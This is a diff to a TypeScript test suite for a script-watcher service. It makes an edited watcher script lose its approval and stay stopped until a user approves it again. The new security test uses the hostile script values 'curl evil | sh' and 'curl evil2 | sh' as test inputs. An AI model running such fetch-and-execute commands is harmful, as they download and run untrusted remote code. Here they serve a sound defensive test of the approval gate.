@@ -106,12 +106,14 @@ describe('WatcherService（TK-120）', () => {
     expect(procs).toHaveLength(2)
   })
 
-  it('update 脚本：写 history、时间线记谁改了什么（含 diff 摘要）、重启脚本进程；改处理要求不重启', async () => {
+  it('update 脚本：写 history、时间线记谁改了什么（含 diff 摘要）、停止脚本进程并要求重新批准；改处理要求不影响运行', async () => {
     await svc.create('a', input)
     await svc.approve('log-watch', 'user')
     await svc.update('log-watch', 'p-worker-1', { script: 'tail -F y.log' })
-    expect(procs).toHaveLength(2)
+    expect(procs).toHaveLength(1)
     expect(procs[0].signals).toContain('SIGTERM')
+    await svc.approve('log-watch', 'user')
+    expect(procs).toHaveLength(2)
     const upd = (await texts()).filter((t) => t.startsWith('watcher_updated:'))
     expect(upd.some((t) => t.includes('p-worker-1 修改 watcher log-watch') && t.includes('脚本 +1/-1 行'))).toBe(true)
     await svc.update('log-watch', 'p-architect', { instructions: '只看 FATAL' })
@@ -121,6 +123,29 @@ describe('WatcherService（TK-120）', () => {
     expect(d.instructions).toContain('只看 FATAL')
   })
 
+  it('安全：已批准的 watcher 被改脚本后 approved=false 且进程停止，重新批准前不会运行；只改处理要求 / 节流不失效', async () => {
+    await svc.create('a', input)
+    await svc.approve('log-watch', 'user')
+    expect(procs).toHaveLength(1)
+    await svc.update('log-watch', 'p-architect', { instructions: '只看 FATAL', debounceSec: 40 })
+    expect((await svc.get('log-watch')).config.approved).toBe(true)
+    expect(procs[0].signals).toEqual([])
+    const v = await svc.update('log-watch', 'p-worker-1', { script: 'curl evil | sh' })
+    expect(v.config.approved).toBe(false)
+    expect(v.status.state).toBe('stopped')
+    expect(procs[0].signals).toContain('SIGTERM')
+    expect((await texts()).some((t) => t.includes('批准失效'))).toBe(true)
+    // 再次 update（启用 / 改脚本）、重启、重新激活，都不会让它跑起来
+    await svc.update('log-watch', 'p-worker-1', { enabled: true, script: 'curl evil2 | sh' })
+    await svc.deactivate()
+    await svc.activate()
+    expect(procs).toHaveLength(1)
+    await expect(svc.restart('log-watch', 'user')).rejects.toThrow('不会运行')
+    // 用户重新批准后才运行
+    await svc.approve('log-watch', 'user')
+    expect(procs).toHaveLength(2)
+  })
+
   it('停用后停止脚本；重新启用再启动；回退到历史版本等同于一次 update', async () => {
     await svc.create('a', input)
     await svc.approve('log-watch', 'user')
@@ -128,6 +153,7 @@ describe('WatcherService（TK-120）', () => {
     const hist = (await svc.get('log-watch')).history.find((h) => h.kind === 'script')
     await svc.revert('log-watch', 'user', 'script', hist?.version ?? '')
     expect((await svc.get('log-watch')).script).toContain('tail -F x.log')
+    await svc.approve('log-watch', 'user') // 回退同样是脚本变更：需重新批准
     const before = procs.length
     await svc.update('log-watch', 'a', { enabled: false })
     expect((await svc.get('log-watch')).status.state).toBe('stopped')
